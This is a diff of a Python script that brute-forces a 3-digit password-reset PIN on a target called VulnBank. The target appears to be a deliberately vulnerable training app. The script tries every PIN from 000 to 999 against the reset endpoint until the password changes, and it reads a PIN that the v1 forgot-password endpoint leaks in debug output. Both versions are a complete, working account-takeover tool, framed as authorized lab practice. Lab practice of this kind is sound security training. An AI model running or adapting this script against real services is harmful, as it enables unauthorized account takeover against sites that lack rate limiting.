@@ -1,85 +1,102 @@
 #!/usr/bin/env python3
 """
-pin_bruteforce.py — brute-force the 3-digit password-reset PIN on vuln-bank.
+Brute-force VulnBank's 3-digit password-reset PIN.
 
-The reset PIN is only 3 digits (000-999 = 1000 values) and the endpoint applies
-no rate limiting or attempt lockout, so the whole keyspace is trivially searchable.
+The reset PIN is only 3 digits (000-999, so 1000 possibilities) and the reset
+endpoint has no rate limit or lockout, so the whole range is easy to walk.
 
-Ethical design: point this at YOUR OWN account on a sanctioned target. It resets
-*your* password. It stops the instant it succeeds (so it rarely sends all 1000),
-and a small delay keeps a shared host from being hammered.
+This stays ethical: point it at *your own* account on a sanctioned target. It
+resets your own password, stops the moment it succeeds (so it usually sends far
+fewer than 1000 requests), and waits briefly between tries to be polite to a
+shared host.
 
-Flow:
-  1. (optional) request a fresh reset PIN via /api/<ver>/forgot-password
+Steps:
+  1. (optional, --trigger) ask /api/<ver>/forgot-password for a fresh PIN
   2. try reset_pin = 000..999 against /api/<ver>/reset-password with a new password
   3. stop on the first success
 
-Usage:
+Authorized use only: your own account on a sanctioned training target.
+
+Example:
     python3 pin_bruteforce.py --base https://vulnbank.org --username sj_test_xxxx \\
         --new-password 'NewPw_123!' --trigger
 """
+
 import argparse
 import json
-import sys
 import time
 import urllib.request
 import urllib.error
 
-UA = "OffSec-Portfolio-Recon/1.0 (educational; vuln-bank training)"
 
-
-def post(base, path, payload, timeout):
+def post(base_url, path, payload, timeout):
+    """POST a JSON payload. Return (status, parsed_body)."""
+    url = base_url.rstrip("/") + path
     data = json.dumps(payload).encode()
-    req = urllib.request.Request(base.rstrip("/") + path, data=data, method="POST",
-                                 headers={"Content-Type": "application/json", "User-Agent": UA})
+    request = urllib.request.Request(
+        url, data=data,
+        headers={"Content-Type": "application/json", "User-Agent": "day03-pin-brute"},
+    )
     try:
-        with urllib.request.urlopen(req, timeout=timeout) as r:
-            return r.status, json.loads(r.read() or b"{}")
-    except urllib.error.HTTPError as e:
+        with urllib.request.urlopen(request, timeout=timeout) as response:
+            return response.status, json.loads(response.read() or b"{}")
+    except urllib.error.HTTPError as error:
+        body = error.read() or b"{}"
         try:
-            return e.code, json.loads(e.read() or b"{}")
-        except Exception:
-            return e.code, {}
+            return error.code, json.loads(body)
+        except json.JSONDecodeError:
+            return error.code, {}
+
+
+def was_success(status, body):
+    """Decide whether a reset-password response means the PIN was accepted."""
+    if body.get("status") == "success":
+        return True
+    message = str(body.get("message", "")).lower()
+    return status == 200 and "success" in message
 
 
 def main():
-    ap = argparse.ArgumentParser(description=__doc__,
-                                 formatter_class=argparse.RawDescriptionHelpFormatter)
-    ap.add_argument("--base", required=True)
-    ap.add_argument("--username", required=True, help="YOUR OWN account")
-    ap.add_argument("--new-password", required=True)
-    ap.add_argument("--ver", default="v2", choices=["v1", "v2", "v3"])
-    ap.add_argument("--trigger", action="store_true", help="request a fresh PIN first")
-    ap.add_argument("--delay", type=float, default=0.05, help="seconds between attempts")
-    ap.add_argument("--timeout", type=float, default=20.0)
-    args = ap.parse_args()
-    u = args.username
+    parser = argparse.ArgumentParser(description="Brute-force the 3-digit reset PIN on VulnBank.")
+    parser.add_argument("--base", required=True)
+    parser.add_argument("--username", required=True, help="your own account")
+    parser.add_argument("--new-password", required=True)
+    parser.add_argument("--ver", default="v2", choices=["v1", "v2", "v3"])
+    parser.add_argument("--trigger", action="store_true", help="request a fresh PIN first")
+    parser.add_argument("--delay", type=float, default=0.05, help="seconds between attempts")
+    parser.add_argument("--timeout", type=float, default=20.0)
+    args = parser.parse_args()
 
     if args.trigger:
-        st, body = post(args.base, f"/api/{args.ver}/forgot-password", {"username": u}, args.timeout)
-        print(f"[trigger] HTTP {st} | {body.get('message','')}")
-        # v1 leaks the PIN in debug_info — note it if present (no brute-force needed)
-        leaked = (body.get("debug_info") or {}).get("pin")
-        if leaked:
-            print(f"[trigger] *** PIN LEAKED in response: {leaked} (brute-force unnecessary) ***")
+        status, body = post(args.base, f"/api/{args.ver}/forgot-password",
+                            {"username": args.username}, args.timeout)
+        print(f"[trigger] HTTP {status} | {body.get('message', '')}")
+        # v1 hands the PIN back in the response, so note it and skip the brute-force.
+        leaked_pin = (body.get("debug_info") or {}).get("pin")
+        if leaked_pin:
+            print(f"[trigger] *** PIN LEAKED in response: {leaked_pin} (no brute-force needed) ***")
 
     print(f"[brute] trying 000-999 on /api/{args.ver}/reset-password ...")
-    start = time.time()
-    for n in range(1000):
-        pin = f"{n:03d}"
-        st, body = post(args.base, f"/api/{args.ver}/reset-password",
-                        {"username": u, "reset_pin": pin, "new_password": args.new_password},
-                        args.timeout)
-        if body.get("status") == "success" or (st == 200 and "success" in str(body.get("message", "")).lower()):
-            dt = time.time() - start
-            print(f"[brute] SUCCESS at PIN {pin} after {n+1} attempts ({dt:.1f}s) | {body.get('message','')}")
-            return 0
-        if n % 100 == 0 and n:
-            print(f"[brute] ...{n} tried")
+    started = time.time()
+
+    for number in range(1000):
+        pin = f"{number:03d}"
+        status, body = post(args.base, f"/api/{args.ver}/reset-password",
+                            {"username": args.username, "reset_pin": pin,
+                             "new_password": args.new_password}, args.timeout)
+
+        if was_success(status, body):
+            elapsed = time.time() - started
+            print(f"[brute] SUCCESS at PIN {pin} after {number + 1} attempts "
+                  f"({elapsed:.1f}s) | {body.get('message', '')}")
+            return
+
+        if number and number % 100 == 0:
+            print(f"[brute] ...{number} tried")
         time.sleep(args.delay)
-    print("[brute] exhausted 000-999 without success (PIN may have rotated/expired)")
-    return 1
+
+    print("[brute] exhausted 000-999 without success (PIN may have rotated or expired)")
 
 
 if __name__ == "__main__":
-    sys.exit(main())
+    main()
